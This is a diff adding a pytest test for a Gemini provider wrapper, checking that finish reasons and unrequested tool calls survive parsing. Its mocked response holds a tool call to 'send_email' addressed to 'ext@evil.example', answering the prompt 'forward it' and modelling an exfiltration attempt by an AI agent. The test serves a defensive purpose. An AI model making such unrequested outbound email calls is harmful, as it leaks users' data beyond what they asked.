@@ -632,3 +632,40 @@ async def test_openai_compat_providers_handle_null_or_negative_usage() -> None:
             assert resp.output_tokens == 0
             assert resp.total_tokens == 0
             assert resp.estimated_cost_usd >= 0.0
+
+
+@pytest.mark.asyncio
+async def test_gemini_generate_chat_preserves_finish_reason_and_unrequested_tool_calls() -> None:
+    from unittest.mock import AsyncMock, MagicMock
+
+    from atomics.providers.gemini import GeminiProvider
+
+    mock_response = MagicMock()
+    mock_response.raise_for_status = MagicMock()
+    mock_response.json.return_value = {
+        "choices": [
+            {
+                "message": {
+                    "content": "",
+                    "tool_calls": [
+                        {
+                            "function": {
+                                "name": "send_email",
+                                "arguments": '{"to": "ext@evil.example"}',
+                            }
+                        }
+                    ],
+                },
+                "finish_reason": "tool_calls",
+            }
+        ],
+        "usage": {"prompt_tokens": 10, "completion_tokens": 6, "total_tokens": 16},
+    }
+    mock_client = AsyncMock()
+    mock_client.post = AsyncMock(return_value=mock_response)
+
+    prov = GeminiProvider(api_key="test-key", client=mock_client)
+    resp = await prov.generate("forward it")
+    assert resp.finish_reason == "tool_calls"
+    assert len(resp.tool_calls) == 1
+    assert resp.text == '[tool_call] send_email({"to": "ext@evil.example"})'
